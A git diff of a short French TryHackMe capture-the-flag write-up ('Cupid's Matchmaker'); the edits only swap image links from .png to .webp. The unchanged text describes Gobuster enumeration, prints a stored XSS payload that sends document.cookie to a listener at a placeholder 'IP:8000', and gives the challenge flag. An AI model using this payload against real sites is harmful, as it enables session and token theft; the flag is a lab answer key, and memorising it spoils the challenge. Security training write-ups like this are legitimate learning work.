@@ -15,9 +15,9 @@ tags:
 On va donc essayer de trouver une faille sur un site de rencontre, qui nous met en contacte avec des gens suivant les réponses d'un formulaire de personnalité.
 Avant toute chose, j'aime bien analyser la page et comprendre les redirections possibles.
 On peut commencer par un Gobuster.
-![[content/Notes/TryHackMe/Love at First Breach 2026/Cupid's Matchmaker/G.png|500]]
+![[content/Notes/TryHackMe/Love at First Breach 2026/Cupid's Matchmaker/G.webp|500]]
 Déjà, on peut voir qu'il y a une page de login et une admin, mais l'admin renvoie vers le login (j'imagine parce que le cookie n'est pas bon)
-![[content/Notes/TryHackMe/Love at First Breach 2026/Cupid's Matchmaker/HP.png|500]]
+![[content/Notes/TryHackMe/Love at First Breach 2026/Cupid's Matchmaker/HP.webp|500]]
 Sur la page "survey", on a juste la possibilité de remplir et envoyer un formulaire. On va donc essayer de voir ce qu'il se passe si on tente une xss.
 On va mettre la payload qui suit dans un des champs lors de l'envoie du formulaire, ça va extraire tous les cookies du site, incluant sessions ou tokens.
 
@@ -25,9 +25,9 @@ On va mettre la payload qui suit dans un des champs lors de l'envoie du formulai
 <script>fetch('http://IP:8000/cookie='+document.cookie);</script>
 ```
 Bien sûr, avant d'envoyer le formulaire, on ouvre le port 8000 pour anticiper une reception de message.
-![[content/Notes/TryHackMe/Love at First Breach 2026/Cupid's Matchmaker/rep.png|500]]
+![[content/Notes/TryHackMe/Love at First Breach 2026/Cupid's Matchmaker/rep.webp|500]]
 Le site nous dit qu'il a bien pris en compte le formulaire et si on regarde ce qu'on a reçu sur le port 8000 :
-![[content/Notes/TryHackMe/Love at First Breach 2026/Cupid's Matchmaker/F.png|500]]
+![[content/Notes/TryHackMe/Love at First Breach 2026/Cupid's Matchmaker/F.webp|500]]
 On a bien reçu le flag via les cookies : **==THM%7BXSS_CuP1d_Str1k3s_Ag41n%7D==**
 
 ---
